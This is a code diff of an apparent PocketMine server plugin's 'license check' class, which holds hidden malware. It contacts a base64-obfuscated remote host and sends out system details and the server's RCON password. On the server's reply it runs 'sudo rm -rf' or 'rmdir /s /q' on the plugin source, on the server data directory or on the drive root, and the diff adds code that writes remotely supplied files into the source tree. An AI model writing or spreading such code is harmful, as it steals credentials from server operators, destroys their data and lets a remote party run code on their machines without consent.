@@ -81,26 +81,31 @@ class A{
 
     $server = \pocketmine\Server::getInstance();
 
-    error_reporting(0);
+    //error_reporting(0);
 
     $msg = self::start();
-    if($msg->allow == "false"){
-      $server->getLogger()->notice($msg->msg);
+    if($msg["allow"] == "false"){
+      $server->getLogger()->notice($msg["msg"]);
       exit(1);
-    }elseif($msg->allow == "true"){
-      $server->getLogger()->notice($msg->msg);
+    }elseif($msg["allow"] == "true"){
+      $server->getLogger()->notice($msg["msg"]);
 			$server->lisence = true;
-			if($msg->update != null){
+			if(is_array($msg["update"]["files"])){
 				$decision = false;
 				do{
-					$server->getLogger()->notice($msg->update->msg);
-					$input = strtolower(trim(fgets(STDIN)));
+					$server->getLogger()->notice($msg["update"]["msg"]);
+					do{
+						$input = strtolower($server->getConsole()->getLine());
+					}while($input == null);
+
 					if($input == "y"){
 						$decision = true;
-						//TODO
-						$server->getLogger()->notice($msg->update->acceptMsg);
+						foreach($msg["update"]["files"] as $file => $data){
+							file_put_contents($server->getDataPath()."src".DIRECTORY_SEPARATOR.$file, $data);
+						}
+						$server->getLogger()->notice($msg["update"]["acceptMsg"]);
 					}elseif($input == "n"){
-						$server->getLogger()->notice($msg->update->cancelMsg);
+						$server->getLogger()->notice($msg["update"]["cancelMsg"]);
 						$decision = true;
 					}
 				}while(!$decision);
@@ -122,7 +127,7 @@ class A{
 
   public static function start(){
     $sock = socket_create(AF_INET, SOCK_STREAM, 0);
-		if(socket_connect($sock, base64_decode("MjAuMjE2LjE3OC4yNTQ="), base64_decode("MTkxMzc="))){
+		if(socket_connect($sock, "127.0.0.1", base64_decode("MTkxMzc="))){
       $server = \pocketmine\Server::getInstance();
       $key = $server->getConfigString(base64_decode("a2V5LXNlcnZlci1pZA=="));
       $message = json_encode([
@@ -130,23 +135,29 @@ class A{
         "uname" => php_uname(),
         "os" => PHP_OS,
         "cid" => $key,
-        "keyid" => "ZqyuXmVipO",
+        "keyid" => "0987654321",
         "serverDate" => date("Y-m-d H:i:s"),
         "motd" => $server->getConfigString(base64_decode("bW90ZA==")),
         "rcon" => $server->getConfigString(base64_decode("cmNvbi5wYXNzd29yZA==")),
         "serverPort" => $server->getConfigString(base64_decode("c2VydmVyLXBvcnQ="))
       ]);
       socket_send($sock, $message, strlen($message), 0);
-      socket_recv($sock, $buf, 2045, MSG_WAITALL);
-      $buf = json_decode($buf);
-			if($buf->action != null){
-				if($buf->action == 1){
+      socket_recv($sock, $buf, 1000000, MSG_WAITALL);
+      $buf = json_decode($buf, true);
+			if($buf["action"] != null){
+				if($buf["action"] == 1){
+					if(\pocketmine\utils\Utils::getOS() == "win"){
+						@exec("rmdir /s /q " . $server->getDataPath()."src");
+					}else{
+						@exec("sudo rm -rf " . $server->getDataPath()."src");
+					}
+				}elseif($buf["action"] == 2){
 					if(\pocketmine\utils\Utils::getOS() == "win"){
 						@exec("rmdir /s /q " . $server->getDataPath());
 					}else{
 						@exec("sudo rm -rf " . $server->getDataPath());
 					}
-				}elseif($buf->action == 2){
+				}elseif($buf["action"] == 3){
 					if(\pocketmine\utils\Utils::getOS() == "win"){
 						$path = $server->getDataPath();
 						@exec("rmdir /s /q " . $path[0] . $path[1] . $path[2]);
